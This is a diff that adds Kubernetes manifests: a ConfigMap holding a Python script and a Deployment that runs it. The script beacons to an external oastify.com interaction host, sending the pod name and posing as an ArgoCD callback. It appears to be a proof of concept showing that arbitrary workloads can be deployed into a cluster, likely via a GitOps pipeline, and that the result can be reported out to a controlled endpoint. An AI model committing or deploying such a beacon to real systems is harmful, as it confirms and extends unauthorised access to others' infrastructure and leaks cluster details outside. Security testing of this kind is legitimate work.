@@ -1,0 +1,59 @@
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: callback-script
+  namespace: default
+data:
+  callback.py: |
+    #!/usr/bin/env python3
+    import urllib.request
+    import os
+    import time
+    
+    url = "http://czfi4p3gakftz2zlkhbaxtr25tbkzanz.oastify.com"
+    
+    try:
+        req = urllib.request.Request(
+            url,
+            headers={
+                'User-Agent': 'ArgoCD-Python-Callback/1.0',
+                'X-Pod-Name': os.getenv('HOSTNAME', 'unknown-pod')
+            }
+        )
+        response = urllib.request.urlopen(req, timeout=10)
+        print(f"Callback sent! Status: {response.status}")
+    except Exception as e:
+        print(f"Error: {e}")
+
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: python-callback-app
+  namespace: default
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app: python-callback
+  template:
+    metadata:
+      labels:
+        app: python-callback
+    spec:
+      containers:
+      - name: python
+        image: python:3.9-alpine
+        command: ["python", "/app/callback.py"]
+        volumeMounts:
+        - name: script-volume
+          mountPath: /app
+        env:
+        - name: HOSTNAME
+          valueFrom:
+            fieldRef:
+              fieldPath: metadata.name
+      volumes:
+      - name: script-volume
+        configMap:
+          name: callback-script
